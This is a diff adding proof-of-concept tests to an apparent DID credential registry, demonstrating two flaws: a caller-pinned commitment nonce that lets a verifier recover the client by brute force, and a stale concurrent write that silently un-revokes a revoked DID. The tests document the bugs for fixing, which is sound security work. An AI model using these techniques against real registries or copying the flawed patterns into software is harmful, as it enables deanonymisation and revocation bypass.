+});
+
+// ---------------------------------------------------------------------------
+// 10. Nonces: the commitment nonce is the only thing standing between a client and a lookup
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: the commitment over a client DID is not invertible by anybody who has the
+ * credential. That is the one property the nonce provides, and `clientCommitment`'s own comment
+ * says so ("The nonce keeps the commitment from being a lookup table over a small set of known
+ * client DIDs").
+ *
+ * Actual behaviour: `newCommitmentNonce()` is 32 random bytes, but `issueTierCredential` accepts
+ * any caller-supplied `nonce` with only a 16-character floor, so an authority — or a client
+ * told to "bring your own nonce" — can pin it. A fixed nonce makes the commitment a plain hash
+ * over (client, worker), and a verifier that holds the credential can test every client DID it
+ * knows against it offline. Nothing warns, and the credential looks exactly like one that was
+ * issued with a random nonce.
+ */
+test("poc: a caller-chosen commitment nonce makes the client recoverable by brute force", async () => {
+  const { clientCommitment, issueTierCredential, verifyCommitment } = await import("../src/index.js");
+  const worker = generateAgentIdentity();
+  const client = generateAgentIdentity();
+  const authority = generateAgentIdentity();
+  const fixedNonce = "0".repeat(16); // a counter, a constant, or a "bring your own salt" nonce
+
+  const issued = await issueTierCredential({
+    authorityDid: authority.did,
+    authorityKey: authority.keys.verification,
+    workerDid: worker.did,
+    clientDid: client.did,
+    tier: "gold",
+    nonce: fixedNonce,
+    now: NOW,
+  });
+
+  // A verifier holding the credential and a list of candidate client DIDs recovers the client.
+  const candidates = [generateAgentIdentity().did, client.did, generateAgentIdentity().did];
+  const found = candidates.filter((did) =>
+    verifyCommitment({
+      commitment: issued.commitment,
+      clientDid: did,
+      workerDid: worker.did,
+      nonce: fixedNonce,
+    }),
+  );
+  assert.deepEqual(found, [client.did], "the client named in the credential is recovered from it");
+  assert.equal(
+    issued.commitment,
+    clientCommitment(client.did, worker.did, fixedNonce),
+    "because the commitment is a deterministic hash of two public DIDs and a nonce the caller chose",
+  );
+});
+
+/**
+ * Correct behaviour: a revocation, once recorded, is what the registry and the status list it
+ * publishes both say. Two writers may lose a *new* record; they may not resurrect a revoked one.
+ *
+ * Actual behaviour: a process that reloaded before the revocation and writes after it rewrites
+ * the record with `revoked: false`. The record survives, the revocation does not, the status
+ * list is derived from the record so its bit goes clear, and `POST /verify` answers valid for a
+ * DID the registry revoked a moment earlier. Nothing crashed and nothing was tampered with: two
+ * writes, in an order.
+ */
+test("poc: a stale write un-revokes a DID, and the registry then verifies it", async () => {
+  const dir = mkdtempSync(join(tmpdir(), "oap-unrevoke-"));
+  try {
+    const record = (did: string, tag: string) => ({
+      did,
+      kind: "agent" as const,
+      issuerRole: null,
+      passportHash: `passport-${tag}`,
+      credentialsHash: `credentials-${tag}`,
+      c1Credential: "c1",
+      didDocument: { id: did } as never,
+      now: NOW,
+    });
+    const didX = `did:pangea:${"a".repeat(64)}`;
+    const didY = `did:pangea:${"b".repeat(64)}`;
+    const didZ = `did:pangea:${"c".repeat(64)}`;
+
+    const a = new RegistryStore({ dir });
+    a.register(record(didX, "x"));
+    const b = new RegistryStore({ dir });
+    b.register(record(didY, "y"));
+    a.register(record(didZ, "z")); // A reloads under the lock, so it now holds didY as active
+    assert.equal(a.get(didY)?.revoked, false);
+
+    b.revoke(didY, "revoked at B");
+    assert.equal(new RegistryStore({ dir }).get(didY)?.revoked, true, "B's revocation is on disk");
+
+    a.revoke(didX, "revoked at A"); // A writes its snapshot, in which didY was never revoked
+    const fresh = new RegistryStore({ dir });
+    assert.equal(fresh.get(didY) !== null, true, "the record survives");
+    assert.equal(fresh.get(didY)?.revoked, false, "the revocation does not");
+    assert.deepEqual(
+      fresh.all().filter((entry) => entry.revoked).map((entry) => entry.did),
+      [didX],
+      "and the status list, which is derived from these records, clears the revoked DID's bit",
+    );
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
